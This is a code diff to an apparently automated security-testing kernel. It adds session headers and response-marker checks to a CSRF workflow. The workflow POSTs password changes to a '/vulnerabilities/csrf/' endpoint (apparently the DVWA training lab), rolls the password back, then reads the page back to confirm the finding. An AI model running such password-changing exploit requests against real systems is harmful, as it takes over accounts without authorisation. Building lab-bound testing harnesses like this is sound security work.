@@ -48,6 +48,7 @@ class ToolGatewayResult:
     payload: dict[str, Any] = field(default_factory=dict)
     artifact_refs: dict[str, str] = field(default_factory=dict)
     evidence_refs: tuple[str, ...] = ()
+    request_arguments: dict[str, Any] = field(default_factory=dict)
     error: str = ""
 
     @classmethod
@@ -60,6 +61,7 @@ class ToolGatewayResult:
             payload=dict(value.get("payload") or {}),
             artifact_refs=dict(artifact_refs) if isinstance(artifact_refs, dict) else {},
             evidence_refs=tuple(str(item) for item in evidence_refs),
+            request_arguments=dict(value.get("request_arguments") or {}),
             error=str(value.get("error") or ""),
         )
 
@@ -185,6 +187,7 @@ def normalize_tool_runtime_result(result: Any) -> ToolGatewayResult:
         payload=payload,
         artifact_refs=artifact_refs,
         evidence_refs=tuple(str(item) for item in evidence_refs),
+        request_arguments=dict(getattr(output, "request_arguments", {}) or {}),
         error=str(getattr(output, "stderr") or ""),
     )
 
@@ -221,6 +224,7 @@ class CancellableToolGateway:
 
 class ExecutionKernelState(TypedDict, total=False):
     target: str
+    request_headers: dict[str, str]
     cancelled: bool
     cancellation_reason: str
     tool_calls: int
@@ -241,21 +245,36 @@ def _merge_unique_writes(left: list[str], right: list[str]) -> list[str]:
     return merged
 
 
-def default_csrf_state_change_arguments(target: str) -> dict[str, Any]:
+def default_csrf_state_change_arguments(
+    target: str,
+    *,
+    headers: dict[str, str] | None = None,
+) -> dict[str, Any]:
+    base_headers = dict(headers or {})
+    post_headers = {
+        **base_headers,
+        "Content-Type": "application/x-www-form-urlencoded",
+    }
     return {
         "change": {
             "method": "POST",
             "url": f"{target.rstrip('/')}/vulnerabilities/csrf/",
+            "headers": post_headers,
             "body": "password_new=kernel-spike&password_conf=kernel-spike&Change=Change",
+            "assert_contains": ["Password Changed"],
         },
         "rollback": {
             "method": "POST",
             "url": f"{target.rstrip('/')}/vulnerabilities/csrf/",
+            "headers": post_headers,
             "body": "password_new=password&password_conf=password&Change=Change",
+            "assert_contains": ["Password Changed"],
         },
         "readback": {
             "method": "GET",
             "url": f"{target.rstrip('/')}/vulnerabilities/csrf/",
+            "headers": base_headers,
+            "assert_contains": ["password_new"],
         },
     }
 
@@ -278,6 +297,15 @@ def _state_change_evidence(result: ToolGatewayResult) -> dict[str, Any]:
         )
     if not result.evidence_refs:
         missing.append("target_bound_evidence_ref")
+    for stage_name in required_stage_artifacts:
+        stage = payload.get(stage_name) or {}
+        request = result.request_arguments.get(stage_name) or {}
+        markers = request.get("assert_contains") or []
+        body = str(stage.get("body") or stage.get("response_preview") or "")
+        if not markers:
+            missing.append(f"{stage_name}_assertion")
+        elif not all(str(marker) in body for marker in markers):
+            missing.append(f"{stage_name}_body_marker")
     if result.status != "success":
         return {
             "class": "csrf",
@@ -338,7 +366,10 @@ def compile_execution_kernel(
     def execute(state: ExecutionKernelState) -> dict[str, Any]:
         if cancellation.cancelled:
             return {"cancelled": True, "cancellation_reason": cancellation.reason}
-        arguments = default_csrf_state_change_arguments(state.get("target", ""))
+        arguments = default_csrf_state_change_arguments(
+            state.get("target", ""),
+            headers=state.get("request_headers") or {},
+        )
         result = gateway.execute("http_state_change_workflow", arguments)
         if cancellation.cancelled or result.status == "cancelled":
             return {
@@ -355,6 +386,7 @@ def compile_execution_kernel(
                 "payload": result.payload,
                 "artifact_refs": result.artifact_refs,
                 "evidence_refs": list(result.evidence_refs),
+                "request_arguments": result.request_arguments,
                 "error": result.error,
             },
             "writes": ["tool:http_state_change_workflow"],
@@ -370,6 +402,7 @@ def compile_execution_kernel(
             payload=dict(raw.get("payload") or {}),
             artifact_refs=dict(raw.get("artifact_refs") or {}),
             evidence_refs=tuple(raw.get("evidence_refs") or ()),
+            request_arguments=dict(raw.get("request_arguments") or {}),
             error=str(raw.get("error") or ""),
         )
         return {"finding": _state_change_evidence(result)}
